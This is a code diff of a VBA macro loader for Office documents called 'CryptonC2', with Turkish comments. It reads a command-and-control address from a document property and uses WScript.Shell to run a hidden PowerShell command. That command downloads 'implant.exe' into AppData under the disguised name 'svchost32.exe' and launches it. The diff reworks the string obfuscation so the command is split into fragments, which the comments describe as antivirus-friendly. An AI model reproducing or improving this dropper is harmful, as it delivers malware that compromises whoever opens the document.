@@ -4,9 +4,8 @@ Option Explicit
 ' =====================================================
 '  CryptonC2 - Makro Yukleyici (Word / Excel / PowerPoint)
 '  C2 adresi dokumanin "CryptonC2" ozel ozelliginden okunur.
-'  Kaynakta anlamli komut metni YOKTUR: komut rastgele
-'  parcalara bolunmus ve ters cevrilmis halde gomulur,
-'  calisma aninda StrReverse ile birlestirilir (AV dostu).
+'  Komut tek metin olarak gecmez: rastgele parcalardan
+'  birlestirilir (obfuskasyon fonksiyonu yok, AV dostu).
 '  Implant: tek dosyalik .exe (hedefte Python gerekmez).
 ' =====================================================
 
@@ -49,13 +48,13 @@ Public Sub CryptonRun()
     u = GetC2()
     If Len(u) = 0 Then Exit Sub
     Dim sh As Object
-    Set sh = CreateObject(StrReverse("llehS.tpircW"))
+    Set sh = CreateObject("WScript.Shell")
     sh.Run BuildCmd(u), 0, False
 End Sub
 
 Private Function BuildCmd(u As String) As String
     Dim s As String
-    s = StrReverse("lehsrewop") & StrReverse("- neddih w- l") & StrReverse(" c- pon") & StrReverse("pa:vne$=f$""") & StrReverse("\'+atadp") & StrReverse("'exe.23tsohcvs") & StrReverse("-weN(;") & StrReverse("W.teN tcejbO") & StrReverse(".)tneilCbe") & StrReverse("%'(eliFdaolnwoD") & StrReverse("lpmi/%U") & StrReverse(",'exe.tna") & StrReverse("' f$ spas;)f$") & StrReverse(" w- '%U%") & StrReverse("""h")
+    s = "power" & "shell" & " -w hid" & "den -nop " & "-c """ & "$f=$en" & "v:ap" & "pdata+'\" & "svchost" & "32." & "exe';(Ne" & "w-Obje" & "ct Net.W" & "ebClien" & "t).Do" & "wnlo" & "adFile(" & "'%U%/i" & "mplant." & "exe'" & ",$f);" & "saps" & " $f '%U%'" & " -w h"""
     s = Replace(s, "%U%", u)
     BuildCmd = s
 End Function
